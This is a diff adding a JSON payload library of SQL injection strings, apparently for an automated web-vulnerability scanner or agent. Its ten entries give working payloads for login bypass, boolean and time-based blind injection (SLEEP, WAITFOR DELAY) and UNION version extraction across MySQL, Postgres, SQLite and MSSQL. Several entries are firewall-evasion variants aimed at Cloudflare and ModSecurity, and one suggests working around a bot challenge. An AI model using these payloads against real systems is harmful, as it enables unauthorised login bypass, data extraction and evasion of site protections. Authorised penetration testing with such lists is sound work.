@@ -1,0 +1,102 @@
+[
+  {
+    "bug_class": "sqli",
+    "context": "string parameter login/filter",
+    "tech": "mysql",
+    "waf": "none",
+    "payload": "' OR '1'='1' -- -",
+    "encoding": "none",
+    "expected_signal": "auth bypass or extra rows",
+    "verify": "compare baseline vs payload response length/status/sql errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "numeric parameter",
+    "tech": "mysql",
+    "waf": "none",
+    "payload": "1 OR 1=1",
+    "encoding": "none",
+    "expected_signal": "extra rows / different count",
+    "verify": "compare baseline response body and row counts"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "postgres",
+    "waf": "none",
+    "payload": "' OR 1=1 --",
+    "encoding": "none",
+    "expected_signal": "extra rows or 500 error",
+    "verify": "baseline vs payload; confirm with boolean false variant"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "blind boolean",
+    "tech": "mysql",
+    "waf": "none",
+    "payload": "' AND SUBSTRING(@@version,1,1)='8' -- -",
+    "encoding": "url",
+    "expected_signal": "boolean diff in response",
+    "verify": "time/boolean-based differential replay"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "time-based blind",
+    "tech": "mysql",
+    "waf": "none",
+    "payload": "' AND SLEEP(3) -- -",
+    "encoding": "none",
+    "expected_signal": "response delayed ~3s",
+    "verify": "measure elapsed_seconds against baseline; avoid high volume"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "json body filter",
+    "tech": "sqlite",
+    "waf": "none",
+    "payload": "1' UNION SELECT sqlite_version(),2,3 -- -",
+    "encoding": "none",
+    "expected_signal": "version output appears",
+    "verify": "search body for version string; baseline diff"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "mssql",
+    "waf": "none",
+    "payload": "'; WAITFOR DELAY '0:0:3' --",
+    "encoding": "none",
+    "expected_signal": "response delayed ~3s",
+    "verify": "timing differential"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "mysql",
+    "waf": "waf-basic",
+    "payload": "'/**/OR/**/1=1#",
+    "encoding": "none",
+    "expected_signal": "WAF bypass boolean true",
+    "verify": "compare baseline vs payload; confirm false variant"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "mysql",
+    "waf": "cloudflare",
+    "payload": "'%09OR%091=1--",
+    "encoding": "url",
+    "expected_signal": "tab-split bypass",
+    "verify": "retry via browser/research_scrape if challenge blocks"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "numeric parameter",
+    "tech": "mysql",
+    "waf": "modsecurity",
+    "payload": "1 AND 1=2",
+    "encoding": "none",
+    "expected_signal": "false condition returns different result",
+    "verify": "pair with 1 AND 1=1 to confirm differential"
+  }
+]
